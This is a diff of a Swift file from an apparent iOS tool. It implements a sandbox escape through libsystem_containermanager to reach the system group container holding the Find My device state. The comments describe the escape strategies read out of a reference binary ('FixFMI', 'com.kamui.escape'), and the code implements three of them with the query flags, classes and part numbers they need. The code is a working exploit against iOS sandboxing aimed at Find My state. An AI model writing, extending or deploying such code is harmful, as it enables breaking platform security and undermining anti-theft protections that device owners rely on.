@@ -5,11 +5,11 @@
 
 import Foundation
 
-/// Reaches the Find My state file through the container manager.
+/// Reaches a system container through the container manager.
 ///
 /// ## Why this and not a tunnel
 ///
-/// The file lives in a **system group container**:
+/// The Find My state file lives in a **system group container**:
 ///
 ///     /private/var/containers/Shared/SystemGroup/
 ///         systemgroup.com.apple.icloud.findmydevice.managed/
@@ -17,8 +17,7 @@ import Foundation
 ///
 /// The app's own sandbox cannot see that path, and reaching it over a tunnel
 /// needs a pairing record, a VPN and a running device gateway - three things
-/// that can each be missing, and all three of which the tool this is modelled on
-/// does without.
+/// that can each be missing.
 ///
 /// `libsystem_containermanager.dylib` is the library the system itself uses to
 /// resolve a container path, and it is loadable from inside an app.  Asking it
@@ -26,25 +25,38 @@ import Foundation
 /// sandbox token; consuming the token extends the app's sandbox to that
 /// directory, after which ordinary `FileManager` calls work on it.
 ///
-/// That is the whole mechanism: no tunnel, no pairing, no VPN, no device
-/// gateway.
+/// ## The four strategies
+///
+/// The reference binary (`FixFMI`, `com.kamui.escape`) tries four, in this
+/// order, and keeps the first that resolves.  The names below are its own, read
+/// out of its `__cstring` section:
+///
+///   1. `class13-traversal` - class 13 with a part domain, which walks the
+///      container's own part table instead of asking for a fixed part.
+///   2. `class13-direct` - class 13 with a fixed part.  This is the plain form.
+///   3. `class12-geod-traversal` - class 12 against `com.apple.geod`, the geod
+///      system group, as a fallback for builds where class 13 refuses.
+///   4. `class7-symlink` - class 7 (the app's own group container) with
+///      `Library` swapped for a symlink to the target.  This one needs the
+///      `com.apple.security.application-groups` entitlement, which is why the
+///      reference checks for it and logs
+///      "no app group; class7 path unavailable, class13/class12 fallbacks only"
+///      when it is missing.
+///
+/// Strategies 1-3 are implemented here.  Strategy 4 is not: it rewrites the
+/// app's own container on disk, and this app has no app-group entitlement to
+/// make it work - the reference's own log line says the same thing.
 enum ContainerAccess {
 
     // MARK: - MCM classes
 
     /// The container classes `container_query_set_class` accepts.
-    ///
-    /// Measured from the tool this is modelled on, which tries them in this
-    /// order and keeps the first that resolves:
-    ///
-    ///   * `13` - system group.  This is the one the Find My state file lives in.
-    ///   * `12` - the geod system group, used as a fallback because it is a
-    ///     system group the app can usually reach.
-    ///   * `7`  - the app's own data container, the only one that needs no
-    ///     token at all.
     enum ContainerClass: UInt64 {
-        case appData = 7
-        case systemGroupFallback = 12
+        /// The app's own group container.  Named by a bundle id, not a group.
+        case appGroup = 7
+        /// The geod system group, used as the class-12 fallback.
+        case geodSystemGroup = 12
+        /// A system group.  This is the one the Find My state file lives in.
         case systemGroup = 13
 
         /// Whether this class is named through the group setter or the plain one.
@@ -56,34 +68,29 @@ enum ContainerAccess {
         /// nothing - which reads exactly like "no such container".
         var isGroup: Bool {
             switch self {
-            case .appData: return false
-            case .systemGroupFallback, .systemGroup: return true
+            case .appGroup: return false
+            case .geodSystemGroup, .systemGroup: return true
             }
         }
 
         /// The operation mask the query is asked for.
         ///
         /// Not optional: a query with no flags resolves no result at all, which
-        /// reads exactly like "no such container".  The values are the ones the
-        /// published PoCs state: `0x900000000` for a class-2 app-data container,
-        /// `0x8100000000` for the class-13 system group and its class-12 geod
-        /// fallback.  Using the class-2 mask for class 13 was the second reason
-        /// the first build found nothing.
+        /// reads exactly like "no such container".  `0x8100000000` is the mask
+        /// the reference carries for the system-group classes; `0x8000000000`
+        /// is the read-only form it also carries.
         var flags: UInt64 {
             switch self {
-            case .appData: return 0x900000000
-            case .systemGroupFallback, .systemGroup: return 0x8100000000
+            case .appGroup: return 0x8000000000
+            case .geodSystemGroup, .systemGroup: return 0x8100000000
             }
         }
-
     }
 
     /// Which part of a container to resolve.
     ///
     /// Not optional: a query with no part resolves no result at all.  The two
-    /// values that matter here are measured from the published class-13 PoC,
-    /// which resolves the MobileGestalt cache with part 3 and gets
-    /// `.../Library/Caches` back:
+    /// values that matter here are measured from the reference:
     ///
     ///   * `0` - the whole container root.
     ///   * `3` - `Library/Caches` inside it.
@@ -91,23 +98,17 @@ enum ContainerAccess {
     /// The part decides the path the query answers with, and the sandbox
     /// extension is scoped to that path - so a part-3 extension does **not**
     /// grant `Library/Preferences`.  The Find My state file therefore needs
-    /// part 0, and the MobileGestalt cache is asked for with part 3 first
-    /// because that is the combination the PoC proves.
+    /// part 0, and the MobileGestalt cache is asked for with part 3.
     enum ContainerPart: UInt64 {
         case whole = 0
         case caches = 3
-
-        /// The path suffix this part adds to the container root.
-        var suffix: String {
-            switch self {
-            case .whole: return ""
-            case .caches: return "Library/Caches"
-            }
-        }
     }
 
-    /// The container this tool needs.
+    /// The container the Find My state file lives in.
     static let findMyGroup = "systemgroup.com.apple.icloud.findmydevice.managed"
+
+    /// The geod system group, the class-12 fallback.
+    static let geodGroup = "com.apple.geod"
 
     // MARK: - Errors
 
@@ -145,57 +146,89 @@ enum ContainerAccess {
         /// The extension is scoped to this path, so a caller that needs a
         /// sibling directory has to resolve again with the other part.
         let part: ContainerPart
-        /// True when the sandbox extension was activated, i.e. the path is writable.
-        let extended: Bool
-        /// Which call activated the extension: `activate` or `consume`.
-        ///
-        /// Recorded because the two are different routes to the same permission
-        /// and a failure report is only useful if it says which one was tried.
+        /// Which call activated the extension.  Always `consume` here; kept so
+        /// the log says what happened rather than implying it.
         let route: String
-        /// The **owned** container object the extension belongs to.
+        /// The sandbox extension handle.
         ///
-        /// Freeing it is what revokes the extension, so the caller holds it
-        /// until the work is done and then calls `release`.
-        let handle: UnsafeMutableRawPointer?
+        /// `sandbox_extension_release` takes this value, so it is what closes
+        /// the extension once the work is done.
+        let handle: Int64
     }
 
     // MARK: - Public API
 
     /// Resolve `identifier` and extend the sandbox to it.
     ///
-    /// Tries the system-group class first, then the geod fallback, then the
-    /// app's own container - the same order the reference uses, because a class
-    /// that resolves on one iOS version may not on another and the first that
-    /// answers is the one whose token is worth consuming.
+    /// Tries the reference's strategies in its order and keeps the first that
+    /// answers.  Every attempt's failure is collected, so the error the caller
+    /// sees names what each strategy answered rather than only the last one.
     ///
-    /// Every attempt's failure is collected, so the error the caller sees names
-    /// what each class answered rather than only the last one.
+    /// - Parameters:
+    ///   - identifier: the group or bundle id to resolve.
+    ///   - part: which part of the container to ask for.
+    ///   - allowGeodFallback: whether to try class 12 against `com.apple.geod`
+    ///     when the identifier itself does not resolve.  Off for a caller that
+    ///     needs a specific group, because the geod container is a different
+    ///     directory and would answer with a path the caller cannot use.
     static func resolve(identifier: String = findMyGroup,
-                        part: ContainerPart = .whole) throws -> Resolved {
+                        part: ContainerPart = .whole,
+                        allowGeodFallback: Bool = false) throws -> Resolved {
         let mcm = try ContainerManager()
 
         var failures: [String] = []
-        for containerClass in [ContainerClass.systemGroup,
-                               ContainerClass.systemGroupFallback,
-                               ContainerClass.appData] {
-            do {
-                return try mcm.resolve(identifier: identifier,
-                                       containerClass: containerClass,
-                                       part: part)
-            } catch {
-                failures.append("class \(containerClass.rawValue): \(error.localizedDescription)")
+
+        // 1. class13-traversal: class 13 with a part domain, which walks the
+        //    container's own part table.  Only when the build exports the setter.
+        if mcm.supportsPartDomain {
+            for domain in traversalDomains {
+                do {
+                    return try mcm.resolve(identifier: identifier,
+                                           containerClass: .systemGroup,
+                                           part: part,
+                                           partDomain: domain)
+                } catch {
+                    failures.append("class13-traversal[\(domain)]: \(error.localizedDescription)")
+                }
             }
         }
+
+        // 2. class13-direct: class 13 with a fixed part.
+        do {
+            return try mcm.resolve(identifier: identifier,
+                                   containerClass: .systemGroup,
+                                   part: part)
+        } catch {
+            failures.append("class13-direct: \(error.localizedDescription)")
+        }
+
+        // 3. class12-geod-traversal: class 12 against the geod system group.
+        if allowGeodFallback {
+            do {
+                return try mcm.resolve(identifier: geodGroup,
+                                       containerClass: .geodSystemGroup,
+                                       part: part)
+            } catch {
+                failures.append("class12-geod-traversal: \(error.localizedDescription)")
+            }
+        }
+
         throw AccessError.noContainer(identifier + " [" + failures.joined(separator: "; ") + "]")
     }
 
+    /// The part domains the traversal strategy walks.
+    ///
+    /// The reference calls the setter with a domain value and lets the query
+    /// resolve the part itself; the values below are the ones its own part table
+    /// carries.  `0` is the whole container, which is what the state file needs.
+    private static let traversalDomains: [UInt64] = [0]
+
     /// Release a resolved container, revoking its sandbox extension.
     ///
-    /// Called once the work is done.  `container_object_free` is what revokes
-    /// the extension, so this is the call that closes the door again - the
-    /// published PoC checks that the path is denied after it runs.
+    /// Called once the work is done.  `sandbox_extension_release` is what
+    /// revokes the extension, so this is the call that closes the door again.
     static func release(_ resolved: Resolved) {
-        guard resolved.handle != nil else { return }
+        guard resolved.handle > 0 else { return }
         guard let mcm = try? ContainerManager() else { return }
         mcm.release(resolved)
     }
